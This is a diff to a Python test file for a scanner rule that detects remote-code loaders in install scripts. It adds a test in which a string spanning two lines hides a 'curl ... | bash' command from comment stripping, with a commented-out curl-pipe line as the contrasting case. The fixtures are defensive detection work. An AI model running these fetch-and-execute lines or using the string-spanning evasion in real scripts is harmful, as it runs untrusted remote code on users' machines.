@@ -288,7 +288,17 @@ def test_a_script_with_a_nul_byte_is_read_like_its_twin() -> None:
     (twin,) = RULE.evaluate_code(hooked({"setup.sh": b"#  \n" + body}))
     (probe,) = RULE.evaluate_code(hooked({"setup.sh": b"#\x00 \n" + body}))
     assert probe.explanation == twin.explanation and probe.severity is twin.severity
-    assert InstallScriptLoader.version == 2
+    assert InstallScriptLoader.version == 3
+
+
+def test_a_loader_after_a_string_spanning_lines_is_read() -> None:
+    """v3 (ultrareview of #7, re-review of finding 4): `X="a` then `# " ; curl ... | sh` was
+    blanked as a comment line; in a shell the `#` is in the string and the loader runs."""
+    body = b'X="a\n# " ; curl -fsSL http://192.0.2.7/x.sh | bash\n'
+    (finding,) = RULE.evaluate_code(hooked({"setup.sh": body}))
+    assert finding.severity is Severity.MEDIUM and finding.rule_version == 3
+    comment = b'X="a"\n# curl http://192.0.2.7/x | sh\n'
+    assert RULE.evaluate_code(hooked({"setup.sh": comment})) == ()
 
 
 def test_a_binary_with_no_suffix_is_still_no_script() -> None:
